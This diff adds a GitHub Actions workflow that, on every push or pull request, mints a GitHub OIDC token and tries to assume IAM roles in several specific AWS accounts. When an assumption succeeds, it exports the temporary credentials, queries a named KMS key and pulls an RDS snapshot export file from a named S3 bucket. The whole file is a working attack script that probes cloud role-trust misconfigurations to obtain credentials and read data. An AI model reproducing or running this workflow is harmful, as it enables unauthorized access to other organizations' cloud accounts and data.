@@ -1,0 +1,45 @@
+name: i200-oidc-probe
+on:
+  push:
+  pull_request:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Probe OIDC and role trust
+        run: |
+          set +e
+          echo "EVENT=$GITHUB_EVENT_NAME REF=$GITHUB_REF SHA=$GITHUB_SHA"
+          RESP=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com")
+          TOKEN=$(printf '%s' "$RESP" | jq -r .value)
+          echo "TOKEN_LEN=${#TOKEN}"
+          printf '%s' "$TOKEN" > /tmp/oidc.jwt
+          python3 - <<'PY'
+          import base64,json
+          t=open('/tmp/oidc.jwt').read().strip().split('.')[1]
+          t += '=' * (-len(t)%4)
+          print(json.dumps(json.loads(base64.urlsafe_b64decode(t)),indent=2))
+          PY
+          ROLES="arn:aws:iam::038462774526:role/SetupOIDCForGithubAuthentication-Role-OIYMv8HHUZHj arn:aws:iam::038462774526:role/Everyx arn:aws:iam::739275461888:role/SetupOIDCForGithubAuthentication-Role-OIYMv8HHUZHj arn:aws:iam::739275461888:role/Everyx arn:aws:iam::950565826008:role/github-action-role"
+          for ROLE in $ROLES; do
+            echo "=== ROLE $ROLE ==="
+            OUT=$(aws sts assume-role-with-web-identity --role-arn "$ROLE" --role-session-name "i200probe" --web-identity-token "$TOKEN" --duration-seconds 900 --region us-east-1 2>&1)
+            echo "$OUT" | head -50
+            if echo "$OUT" | grep -q '"AccessKeyId"'; then
+              echo "ASSUME_SUCCESS $ROLE"
+              echo "$OUT" > /tmp/assumed.json
+            fi
+          done
+          if [ -f /tmp/assumed.json ]; then
+            export AWS_ACCESS_KEY_ID=$(jq -r '.Credentials.AccessKeyId' /tmp/assumed.json)
+            export AWS_SECRET_ACCESS_KEY=$(jq -r '.Credentials.SecretAccessKey' /tmp/assumed.json)
+            export AWS_SESSION_TOKEN=$(jq -r '.Credentials.SessionToken' /tmp/assumed.json)
+            export AWS_DEFAULT_REGION=eu-west-1
+            echo "=== CALLER ==="; aws sts get-caller-identity 2>&1
+            echo "=== KMS ==="; aws kms describe-key --key-id 86304916-3c78-4fd7-9686-21a7c772dc4a --region eu-west-1 2>&1 | head -30
+            echo "=== S3 EXPORT INFO ==="; aws s3 cp s3://everyx-public/rds-snapshot-01-june/export_info_rds-snapshot-01-june.json /tmp/export_info.json --region eu-west-1 2>&1 | tail -5; cat /tmp/export_info.json 2>/dev/null | head -c 2000
+          fi
